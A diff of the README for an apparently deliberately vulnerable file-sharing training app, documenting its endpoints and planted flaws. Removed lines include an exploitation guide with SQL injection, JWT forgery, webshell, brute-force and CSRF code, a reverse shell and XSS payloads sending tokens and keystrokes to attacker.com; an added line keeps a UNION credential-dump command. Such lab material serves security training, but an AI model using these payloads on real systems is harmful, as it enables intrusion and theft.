@@ -46,7 +46,7 @@ This platform simulates a real-world file-sharing application with intentionally
 | Component | Technology | Version |
 |-----------|------------|---------|
 | Backend Framework | FastAPI | 0.100+ |
-| Database | PostgreSQL | 15+ |
+| Database | PostgreSQL/SQLite | 15+ |
 | ORM | SQLAlchemy | 2.0+ |
 | Template Engine | Jinja2 | 3.1+ |
 | Frontend CSS | Bootstrap | 5.3 |
@@ -76,6 +76,7 @@ This platform simulates a real-world file-sharing application with intentionally
 │  ┌─────────────────────────────────────────────────────────────────────────┐│
 │  │  localStorage: { token: "eyJ...", user: {...} }                        ││
 │  │  Exposed: API_KEY, API_SECRET in static/js/app.js                      ││
+│  │  Hidden Admin Panel: Only visible to authenticated admins              ││
 │  └─────────────────────────────────────────────────────────────────────────┘│
 └─────────────────────────────────────────────────────────────────────────────┘
                                       │
@@ -93,26 +94,36 @@ This platform simulates a real-world file-sharing application with intentionally
 │  │  ┌────────────┐ ┌────────────┐ ┌────────────┐ ┌────────────┐ ┌────────┐││
 │  │  │ /api/auth  │ │ /api/files │ │/api/comments││ /api/admin │ │/api/   │││
 │  │  │ register   │ │ upload     │ │ GET/POST   │ │ users      │ │search  │││
-│  │  │ login      │ │ download   │ │ {file_id}  │ │ elevate    │ │ ?query │││
-│  │  │ (MD5 hash) │ │ delete     │ │ (XSS vuln) │ │ (no auth)  │ │ (SQLi) │││
-│  │  │ (weak JWT) │ │ (traversal)│ │            │ │            │ │        │││
+│  │  │ login      │ │ download   │ │ share      │ │ elevate    │ │ ?query │││
+│  │  │ api-token  │ │ history    │ │ {file_id}  │ │ audit-logs │ │advanced│││
+│  │  │ user-info  │ │ delete     │ │ (XSS vuln) │ │ (hidden)   │ │ (SQLi) │││
+│  │  │ (MD5 hash) │ │ (traversal)│ │            │ │            │ │        │││
+│  │  │ (weak JWT) │ │ (IDOR)     │ │            │ │            │ │        │││
 │  │  └────────────┘ └────────────┘ └────────────┘ └────────────┘ └────────┘││
 │  └─────────────────────────────────────────────────────────────────────────┘│
 └─────────────────────────────────────────────────────────────────────────────┘
                                       │
                                       ▼ SQLAlchemy
 ┌─────────────────────────────────────────────────────────────────────────────┐
-│                           POSTGRESQL DATABASE                                │
-│  ┌──────────────────┐  ┌──────────────────┐  ┌──────────────────┐          │
-│  │     users        │  │     files        │  │    comments      │          │
-│  │  - id            │  │  - id            │  │  - id            │          │
-│  │  - username      │  │  - filename      │  │  - content       │          │
-│  │  - password(MD5) │  │  - filepath      │  │  - file_id (FK)  │          │
-│  │  - email         │  │  - is_public     │  │  - author_id(FK) │          │
-│  │  - is_admin      │  │  - owner_id (FK) │  │  - created_at    │          │
-│  │  - created_at    │  │  - uploaded_at   │  │                  │          │
-│  └──────────────────┘  │  - description   │  └──────────────────┘          │
-│                        └──────────────────┘                                  │
+│                           DATABASE (PostgreSQL/SQLite)                       │
+│  ┌──────────────┐  ┌──────────────┐  ┌──────────────┐  ┌──────────────┐    │
+│  │    users     │  │    files     │  │   sessions   │  │  api_tokens  │    │
+│  │  - id        │  │  - id        │  │  - id        │  │  - id        │    │
+│  │  - username  │  │  - filename  │  │  - user_id   │  │  - user_id   │    │
+│  │  - password  │  │  - filepath  │  │  - token     │  │  - token     │    │
+│  │  - email     │  │  - is_public │  │  - ip_addr   │  │  - perms     │    │
+│  │  - is_admin  │  │  - owner_id  │  │  - expires   │  │  - is_active │    │
+│  │  - role      │  │  - version   │  │              │  │              │    │
+│  └──────────────┘  └──────────────┘  └──────────────┘  └──────────────┘    │
+│                                                                              │
+│  ┌──────────────┐  ┌──────────────┐  ┌──────────────┐  ┌──────────────┐    │
+│  │  comments    │  │ file_shares  │  │file_versions │  │  audit_logs  │    │
+│  │  - id        │  │  - id        │  │  - id        │  │  - id        │    │
+│  │  - content   │  │  - file_id   │  │  - file_id   │  │  - action    │    │
+│  │  - file_id   │  │  - user_id   │  │  - version   │  │  - user_id   │    │
+│  │  - author_id │  │  - share_tok │  │  - filepath  │  │  - details   │    │
+│  │  - reply_to  │  │  - permission│  │  - created   │  │  - severity  │    │
+│  └──────────────┘  └──────────────┘  └──────────────┘  └──────────────┘    │
 └─────────────────────────────────────────────────────────────────────────────┘
                                       │
                                       ▼ File System
@@ -123,7 +134,7 @@ This platform simulates a real-world file-sharing application with intentionally
 └─────────────────────────────────────────────────────────────────────────────┘
 ```
 
-### Directory Structure Explained
+### Directory Structure
 
 ```
 vulnerable-file-sharing/
@@ -136,51 +147,68 @@ vulnerable-file-sharing/
 │   │   ├── auth.py                  # Authentication endpoints
 │   │   │   ├── POST /api/auth/register
 │   │   │   ├── POST /api/auth/login
+│   │   │   ├── POST /api/auth/api-token/create
+│   │   │   ├── GET /api/auth/api-token/list
+│   │   │   ├── GET /api/auth/user-info/{id}
 │   │   │   ├── hash_password()      # Uses MD5 (VULNERABLE)
 │   │   │   ├── create_token()       # Supports "none" algorithm (VULNERABLE)
 │   │   │   └── verify_token()       # No signature verification (VULNERABLE)
 │   │   │
 │   │   ├── files.py                 # File management endpoints
 │   │   │   ├── POST /api/files/upload
-│   │   │   ├── GET /api/files/{id}
+│   │   │   ├── GET /api/files/{id}              # IDOR (VULNERABLE)
 │   │   │   ├── GET /api/files/{id}/info
+│   │   │   ├── PUT /api/files/{id}/update
 │   │   │   ├── DELETE /api/files/{id}
-│   │   │   └── GET /api/files/download/path  # Path traversal (VULNERABLE)
+│   │   │   ├── POST /api/files/{id}/share
+│   │   │   ├── GET /api/files/{id}/history
+│   │   │   └── GET /api/files/download/path     # Path traversal (VULNERABLE)
 │   │   │
 │   │   ├── comments.py              # Comment system endpoints
 │   │   │   ├── GET /api/comments/{file_id}
-│   │   │   └── POST /api/comments/{file_id}  # XSS possible (VULNERABLE)
+│   │   │   └── POST /api/comments/{file_id}     # XSS possible (VULNERABLE)
 │   │   │
-│   │   ├── admin.py                 # Admin panel endpoints
-│   │   │   ├── GET /api/admin/users          # No auth check (VULNERABLE)
-│   │   │   └── POST /api/admin/elevate/{id}  # No auth check (VULNERABLE)
+│   │   ├── admin.py                 # Admin panel endpoints (HIDDEN)
+│   │   │   ├── GET /api/admin/users             # No auth check (VULNERABLE)
+│   │   │   ├── GET /api/admin/users/{id}/files  # IDOR (VULNERABLE)
+│   │   │   ├── POST /api/admin/elevate/{id}     # No auth check (VULNERABLE)
+│   │   │   ├── POST /api/admin/demote/{id}
+│   │   │   ├── POST /api/admin/disable/{id}
+│   │   │   ├── GET /api/admin/audit-logs        # Info disclosure (VULNERABLE)
+│   │   │   ├── DELETE /api/admin/file/{id}
+│   │   │   └── GET /api/admin/stats
 │   │   │
 │   │   └── search.py                # Search functionality
-│   │       └── GET /api/search/?query=       # SQL injection (VULNERABLE)
+│   │       ├── GET /api/search/?query=          # SQL injection (VULNERABLE)
+│   │       ├── GET /api/search/advanced         # ORDER BY injection (VULNERABLE)
+│   │       └── GET /api/search/by-hash          # Hash enumeration (VULNERABLE)
 │   │
 │   ├── database/
-│   │   └── config.py                # Database connection configuration
-│   │       └── DATABASE_URL from environment
+│   │   └── config.py                # Database configuration (SQLite fallback)
 │   │
-│   └── models/
-│       └── models.py                # SQLAlchemy ORM models
-│           ├── User model
-│           ├── File model
-│           └── Comment model
+│   ├── models/
+│   │   └── models.py                # SQLAlchemy ORM models
+│   │       ├── User, Session, APIToken
+│   │       ├── File, FileVersion, FileShare
+│   │       ├── Comment, AuditLog
+│   │
+│   └── utils/
+│       ├── auth_utils.py            # Centralized authentication helper
+│       └── logging.py               # Security event logging
 │
 ├── templates/
 │   ├── components/
-│   │   ├── header.html              # Navigation bar, includes Bootstrap
+│   │   ├── header.html              # Navigation (Admin hidden by default)
 │   │   └── footer.html              # Footer, includes app.js
 │   │
 │   └── pages/
 │       ├── home.html                # Landing page
-│       ├── login.html               # Login form with inline JS
+│       ├── login.html               # Login form
 │       ├── register.html            # Registration form
 │       ├── upload.html              # File upload form
 │       ├── files.html               # File listing page
 │       ├── file_detail.html         # Single file view with comments (XSS)
-│       ├── admin.html               # Admin panel UI
+│       ├── admin.html               # Admin panel UI (discoverable)
 │       └── search.html              # Search interface
 │
 ├── static/
@@ -190,47 +218,14 @@ vulnerable-file-sharing/
 │   └── js/
 │       └── app.js                   # Contains EXPOSED secrets (VULNERABLE)
 │           ├── API_KEY = "hardcoded_api_key_abc123"
-│           └── API_SECRET = "super_secret_key_12345"
+│           ├── API_SECRET = "super_secret_key_12345"
+│           └── Admin panel visibility logic (client-side bypass possible)
 │
 ├── uploads/                         # File storage directory
-│   └── .gitkeep                     # Keeps directory in git
 │
 ├── seed_data.py                     # Database seeding script
-│   └── Creates admin and testuser accounts
 │
 └── README.md                        # This documentation
-```
-
-### Request Flow
-
-```
-User Request → FastAPI Router → Dependency Injection → Handler Function → Response
-                    │                    │
-                    │                    └── get_db() provides database session
-                    │                    └── get_current_user() extracts JWT (if any)
-                    │
-                    └── Matches route pattern to appropriate handler
-```
-
-### Authentication Flow
-
-```
-┌─────────┐      ┌─────────────────┐      ┌──────────────────┐
-│  User   │ ──── │ POST /api/auth/ │ ──── │ Verify Password  │
-│ submits │      │     login       │      │ (MD5 comparison) │
-│ creds   │      └─────────────────┘      └──────────────────┘
-└─────────┘                                        │
-                                                   ▼
-┌─────────────────┐      ┌──────────────────┐     ┌───────────────┐
-│ Store in        │ ◄─── │  Return JWT      │ ◄── │ Create JWT    │
-│ localStorage    │      │  + User Info     │     │ (weak secret) │
-└─────────────────┘      └──────────────────┘     └───────────────┘
-         │
-         ▼
-┌─────────────────────────────────────────────────────────────────┐
-│ All subsequent requests include:                                 │
-│ Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...   │
-└─────────────────────────────────────────────────────────────────┘
 ```
 
 ---
@@ -246,49 +241,44 @@ User Request → FastAPI Router → Dependency Injection → Handler Function �
 │ id (PK)          │───┐   │ id (PK)          │───┐   │ id (PK)          │
 │ username (UNIQUE)│   │   │ filename         │   │   │ content          │
 │ password (MD5)   │   │   │ filepath         │   │   │ created_at       │
-│ email            │   │   │ is_public        │   │   │ file_id (FK)  ───┼───┘
-│ is_admin         │   └──▶│ owner_id (FK)    │   └──▶│ author_id (FK)───┘
-│ created_at       │       │ uploaded_at      │       │                  │
-└──────────────────┘       │ description      │       └──────────────────┘
-                           └──────────────────┘
-```
-
-### Table Definitions
-
-**Users Table**
-```sql
-CREATE TABLE users (
-    id SERIAL PRIMARY KEY,
-    username VARCHAR UNIQUE NOT NULL,
-    password VARCHAR NOT NULL,        -- Stored as MD5 hash
-    email VARCHAR,
-    is_admin BOOLEAN DEFAULT FALSE,
-    created_at TIMESTAMP DEFAULT NOW()
-);
-```
-
-**Files Table**
-```sql
-CREATE TABLE files (
-    id SERIAL PRIMARY KEY,
-    filename VARCHAR NOT NULL,
-    filepath VARCHAR NOT NULL,
-    is_public BOOLEAN DEFAULT TRUE,
-    owner_id INTEGER REFERENCES users(id),
-    uploaded_at TIMESTAMP DEFAULT NOW(),
-    description TEXT
-);
-```
-
-**Comments Table**
-```sql
-CREATE TABLE comments (
-    id SERIAL PRIMARY KEY,
-    content TEXT NOT NULL,            -- No sanitization (XSS vulnerable)
-    file_id INTEGER REFERENCES files(id),
-    author_id INTEGER REFERENCES users(id),
-    created_at TIMESTAMP DEFAULT NOW()
-);
+│ email            │   │   │ is_public        │   │   │ edited_at        │
+│ is_admin         │   └──▶│ owner_id (FK)    │   └──▶│ file_id (FK)     │
+│ role             │       │ uploaded_at      │       │ author_id (FK)   │
+│ is_active        │       │ description      │       │ reply_to (FK)    │
+│ bio              │       │ file_size        │       │ is_deleted       │
+│ last_login       │       │ content_hash     │       └──────────────────┘
+│ created_at       │       │ download_count   │
+└──────────────────┘       │ version          │
+        │                  │ is_deleted       │
+        │                  └──────────────────┘
+        │                          │
+        ▼                          ▼
+┌──────────────────┐       ┌──────────────────┐       ┌──────────────────┐
+│    SESSIONS      │       │   FILE_SHARES    │       │  FILE_VERSIONS   │
+├──────────────────┤       ├──────────────────┤       ├──────────────────┤
+│ id (PK)          │       │ id (PK)          │       │ id (PK)          │
+│ user_id (FK)     │       │ file_id (FK)     │       │ file_id (FK)     │
+│ session_token    │       │ shared_with (FK) │       │ version_number   │
+│ ip_address       │       │ permission       │       │ filepath         │
+│ user_agent       │       │ share_token      │       │ created_at       │
+│ created_at       │       │ shared_at        │       │ created_by (FK)  │
+│ expires_at       │       │ expires_at       │       └──────────────────┘
+│ is_active        │       └──────────────────┘
+└──────────────────┘
+        │
+        ▼
+┌──────────────────┐       ┌──────────────────┐
+│   API_TOKENS     │       │   AUDIT_LOGS     │
+├──────────────────┤       ├──────────────────┤
+│ id (PK)          │       │ id (PK)          │
+│ user_id (FK)     │       │ action           │
+│ token            │       │ user_id (FK)     │
+│ name             │       │ details          │
+│ created_at       │       │ severity         │
+│ last_used        │       │ timestamp        │
+│ is_active        │       │ ip_address       │
+│ permissions      │       │ endpoint         │
+└──────────────────┘       └──────────────────┘
 ```
 
 ---
@@ -320,12 +310,16 @@ curl -X POST http://localhost:5000/api/auth/register \
   "user": {
     "id": 3,
     "username": "newuser",
+    "email": "user@example.com",
     "is_admin": false
   }
 }
 ```
 
-**Vulnerability:** No input validation, accepts any password length.
+**Vulnerabilities:**
+- Information disclosure: reveals if username already exists
+- No input validation, accepts any password length
+- Email exposed in response
 
 ---
 
@@ -333,67 +327,41 @@ curl -X POST http://localhost:5000/api/auth/register \
 
 **Description:** Authenticate a user and receive a JWT token.
 
-**Request:**
-```bash
-curl -X POST http://localhost:5000/api/auth/login \
-  -H "Content-Type: application/json" \
-  -d '{
-    "username": "admin",
-    "password": "admin123"
-  }'
-```
+**Response includes:**
+- JWT token
+- Session token (weak generation)
+- User details including role
 
-**Response (200 OK):**
-```json
-{
-  "message": "Login successful",
-  "token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyX2lkIjoxLCJ1c2VybmFtZSI6ImFkbWluIiwiaXNfYWRtaW4iOnRydWV9.signature",
-  "user": {
-    "id": 1,
-    "username": "admin",
-    "is_admin": true
-  }
-}
-```
+**Vulnerabilities:**
+- User enumeration via different error messages
+- MD5 password hashing
+- Weak session token generation
 
-**JWT Token Structure:**
-```
-Header:  {"alg": "HS256", "typ": "JWT"}
-Payload: {"user_id": 1, "username": "admin", "is_admin": true}
-Secret:  super_secret_key_12345
-```
+---
+
+#### POST /api/auth/api-token/create
+
+**Description:** Create a personal API token for programmatic access.
+
+**Vulnerability:** Weak token generation (predictable), tokens exposed in list endpoint.
+
+---
+
+#### GET /api/auth/user-info/{user_id}
+
+**Description:** Get user information by ID.
+
+**Vulnerability:** User enumeration and information disclosure - exposes email, role, bio, file count.
 
 ---
 
 ### File Endpoints
 
-#### POST /api/files/upload
-
-**Description:** Upload a file to the server.
-
-**Request:**
-```bash
-curl -X POST http://localhost:5000/api/files/upload \
-  -H "Authorization: Bearer YOUR_TOKEN" \
-  -F "file=@/path/to/file.txt" \
-  -F "is_public=true" \
-  -F "description=My file description"
-```
-
-**Vulnerability:** Accepts ANY file type including .php, .py, .exe, .sh
-
----
-
 #### GET /api/files/{file_id}
 
 **Description:** Download a file by ID.
 
-**Request:**
-```bash
-curl http://localhost:5000/api/files/1 -o downloaded_file
-```
-
-**Vulnerability:** No ownership check - any user can download any file (IDOR).
+**Vulnerability:** IDOR - No ownership check. Any user can download any file (public or private) by guessing the file ID.
 
 ---
 
@@ -410,137 +378,56 @@ curl "http://localhost:5000/api/files/download/path?path=/etc/passwd"
 
 ---
 
-#### DELETE /api/files/{file_id}
+#### POST /api/files/{file_id}/share
 
-**Description:** Delete a file.
+**Description:** Share a file with another user.
 
-**Request:**
-```bash
-curl -X DELETE http://localhost:5000/api/files/1 \
-  -H "Authorization: Bearer YOUR_TOKEN"
-```
+**Response includes share_token for direct access.**
 
-**Vulnerability:** No ownership check - any user can delete any file.
+**Vulnerability:** Weak share token generation.
 
 ---
 
-### Comment Endpoints
+### Admin Endpoints (Hidden)
 
-#### GET /api/comments/{file_id}
-
-**Description:** Get all comments for a file.
-
-**Response:**
-```json
-[
-  {
-    "id": 1,
-    "content": "Nice file!",
-    "author": "admin",
-    "created_at": "2024-01-15T10:30:00"
-  }
-]
-```
-
----
-
-#### POST /api/comments/{file_id}
-
-**Description:** Add a comment to a file.
-
-**Request:**
-```bash
-curl -X POST http://localhost:5000/api/comments/1 \
-  -H "Authorization: Bearer YOUR_TOKEN" \
-  -H "Content-Type: application/json" \
-  -d '{"content": "<script>alert(1)</script>"}'
-```
-
-**Vulnerability:** Content is not sanitized - allows stored XSS.
-
----
-
-### Admin Endpoints
+The admin panel is not visible in the navigation by default. Pentesters must discover it through:
+- Directory enumeration
+- HTML source inspection
+- JavaScript analysis
+- API endpoint fuzzing
 
 #### GET /api/admin/users
 
-**Description:** List all users in the system.
-
-**Request:**
-```bash
-curl http://localhost:5000/api/admin/users \
-  -H "Authorization: Bearer ANY_TOKEN"
-```
-
-**Response:**
-```json
-[
-  {
-    "id": 1,
-    "username": "admin",
-    "email": "admin@vulnapp.com",
-    "is_admin": true,
-    "created_at": "2024-01-15T00:00:00"
-  },
-  {
-    "id": 2,
-    "username": "testuser",
-    "email": "test@vulnapp.com",
-    "is_admin": false,
-    "created_at": "2024-01-15T00:00:00"
-  }
-]
-```
-
-**Vulnerability:** No admin check - any authenticated user can access.
-
----
+**Vulnerability:** No admin check - any authenticated user can access all user data.
 
 #### POST /api/admin/elevate/{user_id}
 
-**Description:** Elevate a user to admin privileges.
+**Vulnerability:** No admin check - any authenticated user can elevate themselves to admin.
 
-**Request:**
-```bash
-curl -X POST http://localhost:5000/api/admin/elevate/2 \
-  -H "Authorization: Bearer ANY_TOKEN"
-```
+#### GET /api/admin/audit-logs
 
-**Response:**
-```json
-{
-  "message": "User testuser elevated to admin"
-}
-```
-
-**Vulnerability:** No admin check - any authenticated user can elevate themselves.
+**Vulnerability:** Exposes security logs including SQL injection attempts, login history.
 
 ---
 
-### Search Endpoint
+### Search Endpoints
 
 #### GET /api/search/?query=
 
-**Description:** Search for files by name or description.
-
-**Request:**
-```bash
-curl "http://localhost:5000/api/search/?query=document"
-```
-
-**Response:**
-```json
-[
-  {
-    "id": 1,
-    "filename": "document.pdf",
-    "description": "Important document",
-    "owner_id": 1
-  }
-]
-```
-
 **Vulnerability:** SQL injection - query is concatenated directly into SQL.
+
+**Exploitation:**
+```bash
+curl "http://localhost:5000/api/search/?query=' UNION SELECT id, username, password, email FROM users--"
+```
+
+#### GET /api/search/advanced
+
+**Vulnerability:** ORDER BY injection via the `order` parameter.
+
+#### GET /api/search/by-hash
+
+**Vulnerability:** File enumeration by content hash - can discover duplicate files.
 
 ---
 
@@ -551,807 +438,112 @@ curl "http://localhost:5000/api/search/?query=document"
 | ID | Vulnerability | OWASP Category | Severity | Location |
 |----|---------------|----------------|----------|----------|
 | V01 | SQL Injection | A03:2021 Injection | CRITICAL | /api/search |
-| V02 | Weak Password Hashing (MD5) | A02:2021 Crypto | HIGH | auth.py |
-| V03 | JWT None Algorithm | A07:2021 Auth | CRITICAL | auth.py |
-| V04 | JWT No Signature Verification | A07:2021 Auth | CRITICAL | auth.py |
-| V05 | Hardcoded Secrets | A02:2021 Crypto | HIGH | auth.py, app.js |
-| V06 | No Token Expiration | A07:2021 Auth | MEDIUM | auth.py |
-| V07 | IDOR File Access | A01:2021 Access | HIGH | files.py |
-| V08 | IDOR File Delete | A01:2021 Access | HIGH | files.py |
-| V09 | Path Traversal | A01:2021 Access | CRITICAL | files.py |
-| V10 | Unrestricted File Upload | A04:2021 Design | HIGH | files.py |
-| V11 | Stored XSS | A03:2021 Injection | HIGH | comments.py |
-| V12 | Broken Admin Access | A01:2021 Access | CRITICAL | admin.py |
-| V13 | Privilege Escalation | A01:2021 Access | CRITICAL | admin.py |
-| V14 | Missing CSRF Protection | A01:2021 Access | MEDIUM | All endpoints |
-| V15 | Missing Rate Limiting | A04:2021 Design | MEDIUM | All endpoints |
-| V16 | Sensitive Data in Frontend | A02:2021 Crypto | HIGH | app.js |
-| V17 | Information Disclosure | A01:2021 Access | LOW | Error messages |
-
----
-
-## Exploitation Guides
-
-### V01: SQL Injection in Search
-
-**Vulnerability Location:** `backend/api/search.py`
-
-**Vulnerable Code:**
-```python
-sql = f"SELECT id, filename, description, owner_id FROM files 
-        WHERE filename LIKE '%{query}%' OR description LIKE '%{query}%'"
-```
-
-**Step-by-Step Exploitation:**
-
-**Step 1: Confirm SQL Injection Exists**
-```bash
-# Normal search
-curl "http://localhost:5000/api/search/?query=test"
-# Response: [] (empty if no files match)
-
-# SQL injection test - always true condition
-curl "http://localhost:5000/api/search/?query=' OR '1'='1"
-# Response: Returns ALL files (if any exist)
-```
-
-**Step 2: Determine Column Count**
-```bash
-# The original query returns 4 columns: id, filename, description, owner_id
-# We need to match this in our UNION
-curl "http://localhost:5000/api/search/?query=' UNION SELECT 1,2,3,4-- "
-# Response: [{"id": 1, "filename": "2", "description": "3", "owner_id": 4}]
-```
-
-**Step 3: Extract User Credentials**
-```bash
-curl "http://localhost:5000/api/search/?query=' UNION SELECT id, username, password, email FROM users-- "
-```
-
-**Expected Response:**
-```json
-[
-  {"id": 1, "filename": "admin", "description": "0192023a7bbd73250516f069df18b500", "owner_id": "admin@vulnapp.com"},
-  {"id": 2, "filename": "testuser", "description": "5f4dcc3b5aa765d61d8327deb882cf99", "owner_id": "test@vulnapp.com"}
-]
-```
-
-**Step 4: Enumerate Database Tables**
-```bash
-curl "http://localhost:5000/api/search/?query=' UNION SELECT table_name, table_schema, table_type, null FROM information_schema.tables WHERE table_schema='public'-- "
-```
-
-**Step 5: Extract Column Names**
-```bash
-curl "http://localhost:5000/api/search/?query=' UNION SELECT column_name, data_type, table_name, null FROM information_schema.columns WHERE table_name='users'-- "
-```
-
-**Automated Exploitation with SQLMap:**
-```bash
-sqlmap -u "http://localhost:5000/api/search/?query=test" \
-  --dbms=postgresql \
-  --dump-all \
-  --batch
-```
-
----
-
-### V02-V06: JWT and Authentication Exploits
-
-**V02: Cracking MD5 Password Hashes**
-
-After extracting hashes via SQL injection:
-```bash
-# Using hashcat
-echo "0192023a7bbd73250516f069df18b500" > hash.txt
-hashcat -m 0 hash.txt /usr/share/wordlists/rockyou.txt
-
-# Using online tools
-# Visit: https://crackstation.net/
-# Paste hash: 0192023a7bbd73250516f069df18b500
-# Result: admin123
-```
-
-**V03: JWT None Algorithm Attack**
-
-```python
-import base64
-import json
-
-# Create a token with "none" algorithm (no signature)
-header = {"alg": "none", "typ": "JWT"}
-payload = {"user_id": 1, "username": "admin", "is_admin": True}
-
-# Base64 encode
-header_b64 = base64.urlsafe_b64encode(json.dumps(header).encode()).decode().rstrip('=')
-payload_b64 = base64.urlsafe_b64encode(json.dumps(payload).encode()).decode().rstrip('=')
-
-# Construct token with empty signature
-token = f"{header_b64}.{payload_b64}."
-print(f"Forged Token: {token}")
-
-# Use it:
-# curl -H "Authorization: Bearer {token}" http://localhost:5000/api/admin/users
-```
-
-**Output:**
-```
-eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VyX2lkIjoxLCJ1c2VybmFtZSI6ImFkbWluIiwiaXNfYWRtaW4iOnRydWV9.
-```
-
-**V05: Using Exposed Secret to Forge JWT**
-
-```python
-import jwt
-
-# Secret found in static/js/app.js
-SECRET = "super_secret_key_12345"
-
-# Create admin token
-payload = {
-    "user_id": 999,
-    "username": "hacker",
-    "is_admin": True
-}
-
-token = jwt.encode(payload, SECRET, algorithm="HS256")
-print(f"Forged Admin Token: {token}")
-```
-
-**Using the Forged Token:**
-```bash
-curl http://localhost:5000/api/admin/users \
-  -H "Authorization: Bearer YOUR_FORGED_TOKEN"
-```
-
----
-
-### V07-V08: IDOR Exploits
-
-**Exploit: Access Private Files**
-
-```bash
-# Login as testuser
-TOKEN=$(curl -s -X POST http://localhost:5000/api/auth/login \
-  -H "Content-Type: application/json" \
-  -d '{"username":"testuser","password":"password"}' | jq -r .token)
-
-# Try to access file ID 1 (belongs to admin)
-curl http://localhost:5000/api/files/1 -o stolen_file.txt
-
-# Try to delete admin's file
-curl -X DELETE http://localhost:5000/api/files/1 \
-  -H "Authorization: Bearer $TOKEN"
-```
-
-**Enumeration Script:**
-```bash
-#!/bin/bash
-# Enumerate all files by ID
-for i in $(seq 1 100); do
-  response=$(curl -s -o /dev/null -w "%{http_code}" \
-    http://localhost:5000/api/files/$i/info)
-  if [ "$response" == "200" ]; then
-    echo "Found file ID: $i"
-    curl -s http://localhost:5000/api/files/$i/info
-  fi
-done
-```
-
----
-
-### V09: Path Traversal
-
-**Step-by-Step:**
-
-```bash
-# Read /etc/passwd
-curl "http://localhost:5000/api/files/download/path?path=/etc/passwd"
-
-# Read application source code
-curl "http://localhost:5000/api/files/download/path?path=main.py"
-curl "http://localhost:5000/api/files/download/path?path=backend/api/auth.py"
-curl "http://localhost:5000/api/files/download/path?path=seed_data.py"
-
-# Read environment variables (if .env exists)
-curl "http://localhost:5000/api/files/download/path?path=.env"
-
-# Traverse directories
-curl "http://localhost:5000/api/files/download/path?path=../../../etc/passwd"
-```
-
-**Interesting Files to Target:**
-- `/etc/passwd` - User list
-- `/etc/shadow` - Password hashes (requires root)
-- `/proc/self/environ` - Environment variables
-- `main.py` - Application entry point
-- `backend/api/auth.py` - Contains JWT secret
-- `seed_data.py` - Contains default passwords
-
----
-
-### V10: Unrestricted File Upload
-
-**Upload Malicious Files:**
-
-```bash
-# Create a PHP webshell
-echo '<?php system($_GET["cmd"]); ?>' > shell.php
-
-# Upload it
-curl -X POST http://localhost:5000/api/files/upload \
-  -H "Authorization: Bearer $TOKEN" \
-  -F "file=@shell.php" \
-  -F "is_public=true"
-
-# Create a Python reverse shell
-cat > reverse.py << 'EOF'
-import socket,subprocess,os
-s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
-s.connect(("attacker.com",4444))
-os.dup2(s.fileno(),0)
-os.dup2(s.fileno(),1)
-os.dup2(s.fileno(),2)
-subprocess.call(["/bin/sh","-i"])
-EOF
-
-curl -X POST http://localhost:5000/api/files/upload \
-  -H "Authorization: Bearer $TOKEN" \
-  -F "file=@reverse.py"
-```
-
----
-
-### V11: Stored XSS
-
-**Basic XSS:**
-```bash
-# Simple alert
-curl -X POST http://localhost:5000/api/comments/1 \
-  -H "Authorization: Bearer $TOKEN" \
-  -H "Content-Type: application/json" \
-  -d '{"content": "<script>alert(\"XSS\")</script>"}'
-```
-
-**Cookie Stealing:**
-```bash
-# Steal cookies/tokens
-curl -X POST http://localhost:5000/api/comments/1 \
-  -H "Authorization: Bearer $TOKEN" \
-  -H "Content-Type: application/json" \
-  -d '{
-    "content": "<script>new Image().src=\"http://attacker.com/steal?token=\"+localStorage.getItem(\"token\")</script>"
-  }'
-```
-
-**Keylogger:**
-```bash
-curl -X POST http://localhost:5000/api/comments/1 \
-  -H "Authorization: Bearer $TOKEN" \
-  -H "Content-Type: application/json" \
-  -d '{
-    "content": "<script>document.onkeypress=function(e){new Image().src=\"http://attacker.com/log?key=\"+e.key}</script>"
-  }'
-```
-
-**Phishing Form:**
-```bash
-curl -X POST http://localhost:5000/api/comments/1 \
-  -H "Authorization: Bearer $TOKEN" \
-  -H "Content-Type: application/json" \
-  -d '{
-    "content": "<form action=\"http://attacker.com/phish\" method=\"POST\"><input name=\"password\" placeholder=\"Re-enter password\" type=\"password\"><button>Submit</button></form>"
-  }'
-```
-
----
-
-### V12-V13: Broken Access Control & Privilege Escalation
-
-**Step 1: Register as Normal User**
-```bash
-curl -X POST http://localhost:5000/api/auth/register \
-  -H "Content-Type: application/json" \
-  -d '{"username":"attacker","password":"password","email":"attacker@evil.com"}'
-```
-
-**Step 2: Extract Token**
-```bash
-TOKEN="YOUR_TOKEN_FROM_RESPONSE"
-```
-
-**Step 3: View All Users (Should Require Admin)**
-```bash
-curl http://localhost:5000/api/admin/users \
-  -H "Authorization: Bearer $TOKEN"
-```
-
-**Step 4: Elevate Yourself to Admin**
-```bash
-# First, find your user ID from the users list (e.g., ID 3)
-curl -X POST http://localhost:5000/api/admin/elevate/3 \
-  -H "Authorization: Bearer $TOKEN"
-```
-
-**Step 5: Verify Admin Access**
-```bash
-# Login again to get new token with is_admin: true
-curl -X POST http://localhost:5000/api/auth/login \
-  -H "Content-Type: application/json" \
-  -d '{"username":"attacker","password":"password"}'
-```
-
----
-
-### V14: CSRF Attack
-
-**Create Malicious HTML Page:**
-```html
-<!DOCTYPE html>
-<html>
-<head><title>Free Gift Card!</title></head>
-<body>
-  <h1>Congratulations! You won a $100 gift card!</h1>
-  <p>Click below to claim:</p>
-  
-  <!-- Hidden form that elevates attacker to admin -->
-  <form id="csrf" action="http://localhost:5000/api/admin/elevate/3" method="POST">
-    <input type="hidden" name="x" value="y">
-  </form>
-  
-  <!-- Auto-submit via JavaScript -->
-  <script>
-    // If user is logged in, their session will be used
-    fetch('http://localhost:5000/api/admin/elevate/3', {
-      method: 'POST',
-      credentials: 'include'
-    });
-  </script>
-  
-  <button onclick="alert('Gift card code: FAKE123')">Claim Now</button>
-</body>
-</html>
-```
-
----
-
-### V15: Brute Force Attack (No Rate Limiting)
-
-**Password Brute Force Script:**
-```python
-import requests
-import sys
-
-url = "http://localhost:5000/api/auth/login"
-username = "admin"
-
-# Common passwords list
-passwords = [
-    "password", "123456", "admin", "admin123", "root",
-    "letmein", "welcome", "monkey", "dragon", "master"
-]
-
-for password in passwords:
-    response = requests.post(url, json={
-        "username": username,
-        "password": password
-    })
-    
-    if response.status_code == 200:
-        print(f"[+] SUCCESS! Password: {password}")
-        print(f"[+] Token: {response.json()['token']}")
-        sys.exit(0)
-    else:
-        print(f"[-] Failed: {password}")
-
